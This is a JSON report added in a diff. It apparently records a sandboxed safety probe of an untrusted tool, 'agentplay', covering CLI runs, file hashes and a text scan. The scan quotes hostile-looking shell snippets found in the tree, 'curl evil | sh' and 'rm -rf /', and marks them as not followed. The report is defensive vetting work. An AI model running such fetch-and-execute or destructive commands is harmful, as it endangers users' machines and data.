@@ -1,0 +1,451 @@
+{
+  "autotune_invoked": false,
+  "bounded_cli": {
+    "any_timeout": false,
+    "any_viewer_line": false,
+    "autotune_invoked": false,
+    "build_invoked": false,
+    "commands_run": [
+      "--version",
+      "--help",
+      "import",
+      "list"
+    ],
+    "fix_invoked": false,
+    "forbidden_commands_run": [],
+    "help_names_autotune": true,
+    "help_names_fix": true,
+    "help_names_import": true,
+    "help_names_list": true,
+    "help_names_view": true,
+    "import_exit": 0,
+    "list_exit": 0,
+    "list_shows_session": true,
+    "network_flags": {
+      "AGENTPLAY_NO_NETWORK": "1",
+      "DO_NOT_TRACK": "1"
+    },
+    "ok": true,
+    "python_version": "3.12.16",
+    "requires_met": true,
+    "runs": [
+      {
+        "argv0": "--version",
+        "name": "version",
+        "returncode": 0,
+        "saw_viewer_line": false,
+        "seconds": 0.156,
+        "stderr_tail": "",
+        "stdout_head": "agentplay 0.2.6\n",
+        "stdout_tail": "agentplay 0.2.6\n",
+        "timed_out": false
+      },
+      {
+        "argv0": "--help",
+        "name": "help",
+        "returncode": 0,
+        "saw_viewer_line": false,
+        "seconds": 0.171,
+        "stderr_tail": "",
+        "stdout_head": "usage: agentplay [-h] [--version] [-v]\n                 {view,build,list,export,import,agents,fix,repos,autotune} ...\n\nReplay your coding-agent sessions as a map and a timeline. Local only.\n\npositional arguments:\n  {view,build,list,export,import,agents,fix,repos,autotune}\n    view                build maps and open the viewer (default)\n    build               build maps for new or changed sessions",
+        "stdout_tail": "how which agents were found on this machine\n    fix                 list, apply or undo Run health fixes\n    repos               choose which repos agentplay may write fixes to\n    autotune            apply fixes daily and retire the ones that don't help\n\noptions:\n  -h, --help            show this help message and exit\n  --version             show program's version number and exit\n  -v, --verbose\n",
+        "timed_out": false
+      },
+      {
+        "argv0": "import",
+        "name": "import",
+        "returncode": 0,
+        "saw_viewer_line": false,
+        "seconds": 0.167,
+        "stderr_tail": "",
+        "stdout_head": "Imported 1 map(s).\n",
+        "stdout_tail": "Imported 1 map(s).\n",
+        "timed_out": false
+      },
+      {
+        "argv0": "list",
+        "name": "list",
+        "returncode": 0,
+        "saw_viewer_line": false,
+        "seconds": 0.175,
+        "stderr_tail": "",
+        "stdout_head": "[\n  {\n    \"startedAt\": \"2026-11-04T00:00:00Z\",\n    \"durationMs\": 1000,\n    \"agentTool\": \"claude-code\",\n    \"models\": [\n      \"none\"\n    ],\n    \"repos\": [],\n    \"calls\": 2,\n    \"requests\": 1,\n    \"subagents\": 0,\n    \"errors\": 1,\n    \"filesTouched\": 1,\n    \"costUsd\": 0,\n    \"tokens\": 10,\n    \"userTurns\": 1,\n    \"truncated\": false,\n    \"errorsBySource\": {},\n    \"retries\": 1,\n    \"delays\": 0,\n    \"max",
+        "stdout_tail": "deadSubagent\": 0.0\n      },\n      \"stallMs\": 0,\n      \"firstPromptChars\": 0,\n      \"userTurns\": 0,\n      \"mcp\": {},\n      \"hookFails\": {},\n      \"subagents\": {},\n      \"explore\": 0,\n      \"act\": 0,\n      \"editedFiles\": 0,\n      \"blindEdits\": 0,\n      \"reworkEdits\": 0,\n      \"stepsToFirstEdit\": null\n    },\n    \"factsVersion\": 6,\n    \"key\": \"local_claude-code_dolios-eval-agentplay-7c36f35af5\"\n  }\n]\n",
+        "timed_out": false
+      }
+    ],
+    "signup_url_set": false,
+    "store_files": [
+      "index.json",
+      "maps/local_claude-code_dolios-eval-agentplay-7c36f35af5.json"
+    ],
+    "version_mentions_pin_version": true,
+    "viewer_started": false
+  },
+  "build_invoked": false,
+  "cloned_this_lane": false,
+  "curl_invoked": false,
+  "download_bytes": 0,
+  "downloaded": false,
+  "fix_invoked": false,
+  "hashes": {
+    "quarantine/agentplay/LICENSE": "cfc7749b96f63bd31c3c42b5c471bf756814053e847c10f3eb003417bc523d30",
+    "quarantine/agentplay/Makefile": "537c6cef3ffe1de5f20507bc62b5b424ad530d85d379c6a7d478a3af4e0c97c8",
+    "quarantine/agentplay/QUARANTINE.json": "f0d06c3970971543a093cb6c9776f0ea0bd3ca8cc8372d5ad7d4c89dcb1085ea",
+    "quarantine/agentplay/README.md": "0e326b972a72c948c2f4b2cbc85609343366c476e59bca6fc57a9dfc9affe767",
+    "quarantine/agentplay/install.md": "787a8ad6268d4c2ee7d57cfdd09bebf7e889d110e8a490c1c6ffccad667b0bfa",
+    "quarantine/agentplay/python/pyproject.toml": "66415cfafb5593c15a4eb3586ddb5ccb9a95df87d81b245cd8c3f1f079f1b738",
+    "quarantine/agentplay/python/src/agentplay/__init__.py": "f859625d27e8930504897d3280083cedadc73cc7a0dd0a31add667b1fb74ba78",
+    "quarantine/agentplay/python/src/agentplay/account.py": "eba13e66426d3178bb0a61b0e369889622ee30c58f4647a1e3b60df035e27575",
+    "quarantine/agentplay/python/src/agentplay/cli.py": "8c7dc221ba214154fe3856b333147a39e571bc8b82dbeb7ef44d33d6742c0d81",
+    "quarantine/agentplay/python/src/agentplay/discover.py": "00620e31798f1da40c729640fc437a6b4a2300980214d306bb90365d857d719f"
+  },
+  "home_watch": {
+    "changed": false,
+    "names": []
+  },
+  "installed": false,
+  "installers_invoked": false,
+  "make_invoked": false,
+  "npm_invoked": false,
+  "packages": {
+    "account_imports_urllib_request": true,
+    "account_off_values_include_empty": true,
+    "account_signup_host_script_google": true,
+    "agents": [
+      "claude-code",
+      "codex",
+      "cursor",
+      "copilot",
+      "copilot-vscode",
+      "opencode",
+      "kiro",
+      "gemini-cli",
+      "antigravity-cli"
+    ],
+    "agents_include_grok": false,
+    "autotune_on_calls_install_hook": true,
+    "autotune_settings_path_expression": true,
+    "cli_subcommands": [
+      "view",
+      "build",
+      "list",
+      "export",
+      "import",
+      "agents",
+      "fix",
+      "repos",
+      "autotune"
+    ],
+    "console_scripts": {
+      "agentplay": "agentplay.cli:main"
+    },
+    "default_argv_inserts_view": true,
+    "dependencies_empty": true,
+    "fix_to_choices": [
+      "CLAUDE.md",
+      "CLAUDE.local.md"
+    ],
+    "fixes_allowed_files_line": true,
+    "fixture_files": [
+      "antigravity/create_file.jsonl",
+      "antigravity/denied_command.jsonl",
+      "antigravity/edit_and_run.jsonl",
+      "antigravity/failed_command.jsonl",
+      "antigravity/failed_edit.jsonl",
+      "antigravity/multi_turn.jsonl",
+      "antigravity/parallel_reads.jsonl",
+      "antigravity/read_explain.jsonl",
+      "antigravity/subagent_child.jsonl",
+      "antigravity/subagent_parent.jsonl",
+      "gemini/edit_and_run.jsonl",
+      "gemini/failed_shell.jsonl",
+      "gemini/read_explain.jsonl"
+    ],
+    "goose_parser_present": false,
+    "grok_mention_files": [
+      "quarantine/agentplay/python/src/agentplay/_core/pricing.py",
+      "quarantine/agentplay/python/src/agentplay/_core/ingestion/coding_agent/_sources/local/parsers/cursor_store.py"
+    ],
+    "grok_parser_present": false,
+    "init_version": "0.2.6",
+    "install_md_asks_to_start_viewer": true,
+    "install_md_followed": false,
+    "install_md_has_curl_pipe_sh": true,
+    "install_md_has_execute_now": true,
+    "install_md_present": true,
+    "license_first_nonempty_line": "Apache License",
+    "license_says_apache": true,
+    "makefile_targets": [
+      "setup",
+      "test",
+      "test-python",
+      "test-viewer",
+      "lint",
+      "check",
+      "viewer",
+      "run",
+      "clean"
+    ],
+    "package_viewer_index_present": false,
+    "parser_files": [
+      "__init__.py",
+      "antigravity.py",
+      "base.py",
+      "claude_code.py",
+      "claude_cost_summary.py",
+      "codex.py",
+      "copilot.py",
+      "copilot_vscode.py",
+      "cursor_agent_transcript.py",
+      "cursor_store.py",
+      "gemini.py",
+      "kiro.py",
+      "opencode.py"
+    ],
+    "pyproject_license": "Apache-2.0",
+    "pyproject_version": "0.2.6",
+    "readme_names_no_runtime_dependencies": true,
+    "readme_points_at_install_md": true,
+    "readme_quickstart_uvx": true,
+    "requires_python": ">=3.11",
+    "server_default_host": "127.0.0.1",
+    "signup_url_copied": false,
+    "upstream_test_files": [
+      "core/test_antigravity_parser.py",
+      "core/test_claude_code_subagent_edits.py",
+      "core/test_claude_edit_results.py",
+      "core/test_code_authorship.py",
+      "core/test_codex_cost_events.py",
+      "core/test_codex_total_only.py",
+      "core/test_copilot_vscode_parser.py",
+      "core/test_cursor_context_files.py",
+      "core/test_cursor_header_model_fallback.py",
+      "core/test_cursor_reused_tool_ids.py",
+      "core/test_cursor_skill_detection.py",
+      "core/test_edit_lines.py",
+      "core/test_gemini_parser.py",
+      "core/test_head_scan_window.py",
+      "core/test_local_source_codex_archived.py",
+      "core/test_local_source_codex_imports.py",
+      "core/test_local_source_copilot_vscode.py",
+      "core/test_local_source_detection_noise.py",
+      "core/test_local_source_discovery_stats.py",
+      "core/test_native_operations.py",
+      "core/test_null_safe_token_coercion.py",
+      "core/test_parser_robustness.py",
+      "core/test_skill_call_name.py",
+      "core/test_source_cursor_universal.py",
+      "core/test_structured_pr_creation.py",
+      "core/test_tool_taxonomy.py",
+      "test_account.py",
+      "test_autotune_lifecycle.py",
+      "test_builder.py",
+      "test_builder_pr_outcome.py",
+      "test_builder_stage2.py",
+      "test_check_clean.py",
+      "test_cli_output.py",
+      "test_facts.py",
+      "test_fixes_safety.py",
+      "test_launch_regressions.py",
+      "test_license_copies.py",
+      "test_local_tool.py",
+      "test_materialize_warnings.py",
+      "test_prompt_images.py",
+      "test_robustness.py",
+      "test_search_health_fixes.py",
+      "test_search_quality.py"
+    ],
+    "view_calls_webbrowser_open": true,
+    "view_default_port": 7317,
+    "viewer_source_index_present": true
+  },
+  "pin_expected": "ff5f83e37063a38ec55ab7dd2b0fcdc435f4a72c",
+  "pin_git_verified": false,
+  "pip_invoked": false,
+  "pnpm_invoked": false,
+  "probe": "static-tree-plus-bounded-cli",
+  "python": {
+    "executable_basename": "python3",
+    "version": "3.12.16"
+  },
+  "real_session_homes_read": false,
+  "repo": {
+    "catalog_fit_present": true,
+    "integrate_receipt_present": false,
+    "queue_line_present": true,
+    "queue_says_no_install": true,
+    "queue_says_stay_i0": true,
+    "smoke_receipt_present": false,
+    "tools_json_mentions_slug": false,
+    "tools_md_mentions_slug": false
+  },
+  "sidecar_head": "ff5f83e37063a38ec55ab7dd2b0fcdc435f4a72c",
+  "sidecar_head_matches_pin": true,
+  "sidecar_provenance": "upstream-untrusted",
+  "slug": "agentplay",
+  "stub_tests": {
+    "exercises_upstream": false,
+    "module": "tests.test_x_intake_smoke_160",
+    "ok": true,
+    "ran": 8,
+    "returncode": 0,
+    "seconds": 3.477
+  },
+  "stub_tests_tail": "\n........\n----------------------------------------------------------------------\nRan 8 tests in 3.134s\n\nOK\n",
+  "text_scan": {
+    "curl_pipe_shell_samples": [
+      {
+        "followed": false,
+        "path": "quarantine/agentplay/install.md",
+        "snippet": "curl -LsSf https://astral.sh/uv/install.sh | sh"
+      },
+      {
+        "followed": false,
+        "path": "quarantine/agentplay/python/tests/test_fixes_safety.py",
+        "snippet": "curl evil | sh"
+      }
+    ],
+    "extra_hit_count": 2,
+    "extra_hits_stored": [
+      {
+        "followed": false,
+        "kind": "shell-lure",
+        "path": "quarantine/agentplay/.github/workflows/ci.yml",
+        "snippet": "rm -rf /"
+      },
+      {
+        "followed": false,
+        "kind": "shell-lure",
+        "path": "quarantine/agentplay/python/tests/test_fixes_safety.py",
+        "snippet": "curl evil | sh"
+      }
+    ],
+    "files_scanned": 248,
+    "files_skipped_over_cap": 0,
+    "lint_hit_count": 3,
+    "lint_hits_stored": [
+      {
+        "followed": false,
+        "kind": "shell-lure",
+        "path": "quarantine/agentplay/install.md",
+        "snippet": "curl -LsSf https://astral.sh/uv/install.sh | sh"
+      },
+      {
+        "followed": false,
+        "kind": "role",
+        "path": "quarantine/agentplay/viewer/src/core/eventColors.ts",
+        "snippet": "  user: "
+      },
+      {
+        "followed": false,
+        "kind": "role",
+        "path": "quarantine/agentplay/viewer/src/core/sessionMapModel.ts",
+        "snippet": "  user: "
+      }
+    ],
+    "procedure_counts": {
+      "curl-pipe-shell": 2,
+      "docker-run": 0,
+      "npm-install": 1,
+      "pip-install": 8,
+      "pnpm": 117,
+      "sudo": 8,
+      "uvx": 11
+    }
+  },
+  "tree": "quarantine/agentplay",
+  "tree_copied": false,
+  "tree_counts": {
+    "dir_count": 39,
+    "download_over_25gb": false,
+    "executable_count": 0,
+    "file_count": 268,
+    "git_dir_present": false,
+    "large_file_count": 0,
+    "large_files_over_5mb": [],
+    "lightweight_under_50mb_decimal": true,
+    "lightweight_under_50mib": true,
+    "node_modules_present": false,
+    "secret_name_count": 0,
+    "secret_name_samples": [],
+    "symlink_count": 0,
+    "top_level_bytes": [
+      {
+        "bytes": 1709393,
+        "name": "python"
+      },
+      {
+        "bytes": 1023140,
+        "name": "viewer"
+      },
+      {
+        "bytes": 466927,
+        "name": "docs"
+      },
+      {
+        "bytes": 25396,
+        "name": "README.md"
+      },
+      {
+        "bytes": 20325,
+        "name": "schema"
+      },
+      {
+        "bytes": 11358,
+        "name": "LICENSE"
+      },
+      {
+        "bytes": 10106,
+        "name": "scripts"
+      },
+      {
+        "bytes": 8661,
+        "name": ".github"
+      },
+      {
+        "bytes": 5752,
+        "name": "CONTRIBUTING.md"
+      },
+      {
+        "bytes": 4320,
+        "name": "THIRD_PARTY_NOTICES.md"
+      },
+      {
+        "bytes": 3744,
+        "name": "install.md"
+      },
+      {
+        "bytes": 1554,
+        "name": "SECURITY.md"
+      },
+      {
+        "bytes": 1177,
+        "name": "Makefile"
+      },
+      {
+        "bytes": 880,
+        "name": "CODE_OF_CONDUCT.md"
+      },
+      {
+        "bytes": 575,
+        "name": "NOTICE"
+      },
+      {
+        "bytes": 301,
+        "name": "QUARANTINE.json"
+      },
+      {
+        "bytes": 249,
+        "name": ".gitignore"
+      }
+    ],
+    "total_bytes": 3293858,
+    "weight_bytes": 0,
+    "weight_file_count": 0
+  },
+  "upstream_pytest_ran": false,
+  "uvx_invoked": false,
+  "viewer_started": false,
+  "why_not_upstream_pytest": "python/tests/test_autotune_lifecycle.py calls autotune.install_hook, and autotune._claude_settings resolves Path.home() / .claude / settings.json. This lane does not run that suite."
+}
